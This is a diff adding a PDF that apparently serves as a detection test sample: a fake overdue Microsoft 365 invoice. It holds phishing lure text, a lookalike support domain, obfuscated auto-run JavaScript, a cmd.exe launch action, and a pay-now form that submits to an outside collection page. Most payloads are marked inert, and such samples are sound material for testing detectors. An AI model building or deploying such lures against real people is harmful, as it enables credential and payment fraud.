@@ -1,0 +1,132 @@
+%PDF-1.7
+%‚„œ”
+1 0 obj
+<< /Type /Catalog /Pages 2 0 R /OpenAction 6 0 R /Names 9 0 R /AcroForm 12 0 R >>
+endobj
+2 0 obj
+<< /Type /Pages /Count 1 /Kids [4 0 R] >>
+endobj
+3 0 obj
+<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>
+endobj
+4 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Resources << /Font << /F1 3 0 R /F2 3 0 R >> >> /Contents 5 0 R /Annots [10 0 R 11 0 R 13 0 R] /AA << /O 7 0 R >> >>
+endobj
+5 0 obj
+<< /Length 476 >>
+stream
+BT
+/F2 18 Tf
+72 740 Td
+22 TL
+(INVOICE INV-88412) Tj
+/F1 11 Tf
+16 TL
+T*
+(Microsoft 365 Business Premium - annual renewal) '
+(Amount due: 1,249.00 USD) '
+(Due date: 24 November 2026 \(OVERDUE\)) '
+() '
+(This document is protected. Click 'View secure document' below) '
+(or enable content to display the invoice.) '
+() '
+([ View secure document ]      [ Pay now ]) '
+() '
+(Payment portal: http://invoice-pay.top/gate.php?inv=88412) '
+(Support: billing@micros0ft-support.top) '
+ET
+endstream
+endobj
+6 0 obj
+<< /Type /Action /S /J#61vaScript /JS 8 0 R >>
+endobj
+7 0 obj
+<< /Type /Action /S /JavaScript /JS (app.alert\('Loading secure invoice...'\);) >>
+endobj
+8 0 obj
+<< /Length 360 >>
+stream
+// TetraTrace training sample: inert. It only shows an alert box.
+var p = ['ht', 'tp:', '//in', 'voice-pay', '.top/', 'gate.php'];
+var u = p.join('');
+var pad = unescape('%u4141%u4141%u4141%u4141'); // looks like spray padding; unused
+app.alert('TetraTrace test document: this PDF is a harmless detection sample.');
+// this.submitForm(u);  disabled on purpose
+
+endstream
+endobj
+9 0 obj
+<< /JavaScript 14 0 R /EmbeddedFiles 15 0 R >>
+endobj
+10 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 520 260 540] /Border [0 0 0] /A << /S /URI /URI (http://invoice-pay.top/gate.php?inv=88412) >> >>
+endobj
+11 0 obj
+<< /Type /Annot /Subtype /Link /Rect [72 560 260 580] /Border [0 0 0] /A << /S /Launch /Win << /F (cmd.exe) /P (/c echo TetraTrace harmless test sample) >> >> >>
+endobj
+12 0 obj
+<< /Fields [13 0 R] >>
+endobj
+13 0 obj
+<< /Type /Annot /Subtype /Widget /FT /Btn /Ff 65536 /T (paynow) /Rect [300 520 420 540] /P 4 0 R /A << /S /SubmitForm /F << /FS /URL /F (http://invoice-pay.top/collect.php) >> /Flags 4 >> >>
+endobj
+14 0 obj
+<< /Names [(init) 6 0 R] >>
+endobj
+15 0 obj
+<< /Names [(invoice-details.txt) 16 0 R] >>
+endobj
+16 0 obj
+<< /Type /Filespec /F (invoice-details.txt) /UF (invoice-details.txt) /Desc (Invoice details) /EF << /F 17 0 R >> >>
+endobj
+17 0 obj
+<< /Length 140 /Type /EmbeddedFile /Subtype /text#2Fplain /Params << /Size 140 /ModDate (D:20261123224512Z) >> >>
+stream
+Invoice INV-88412 details (TetraTrace sample attachment, plain text)
+Amount: 1,249.00 USD
+Pay at: http://invoice-pay.top/gate.php?inv=88412
+
+endstream
+endobj
+18 0 obj
+<< /Title (Invoice INV-88412) /Author (Billing Department) /Subject (Overdue invoice) /Creator (Microsoft Word for Microsoft 365) /Producer (Microsoft: Print To PDF) /CreationDate (D:20261123224512+00'00') /ModDate (D:20261123224512+00'00') >>
+endobj
+xref
+0 19
+0000000000 65535 f 
+0000000015 00000 n 
+0000000112 00000 n 
+0000000169 00000 n 
+0000000239 00000 n 
+0000000425 00000 n 
+0000000952 00000 n 
+0000001014 00000 n 
+0000001112 00000 n 
+0000001523 00000 n 
+0000001585 00000 n 
+0000001740 00000 n 
+0000001918 00000 n 
+0000001957 00000 n 
+0000002164 00000 n 
+0000002208 00000 n 
+0000002268 00000 n 
+0000002401 00000 n 
+0000002689 00000 n 
+trailer
+<< /Size 19 /Root 1 0 R /Info 18 0 R /ID [<9e107d9d372bb6826bd81d3542a419d6> <9e107d9d372bb6826bd81d3542a419d6>] >>
+startxref
+2949
+%%EOF
+18 0 obj
+<< /Title (Invoice INV-88412) /Author (Billing Department) /Subject (Overdue invoice) /Creator (Microsoft Word for Microsoft 365) /Producer (PyPDF2 1.26.0) /CreationDate (D:20261123224512+00'00') /ModDate (D:20261124013001+00'00') >>
+endobj
+xref
+0 1
+0000000000 65535 f 
+18 1
+0000003484 00000 n 
+trailer
+<< /Size 19 /Root 1 0 R /Info 18 0 R /Prev 2949 /ID [<9e107d9d372bb6826bd81d3542a419d6> <9e107d9d372bb6826bd81d3542a419d6>] >>
+startxref
+3734
+%%EOF
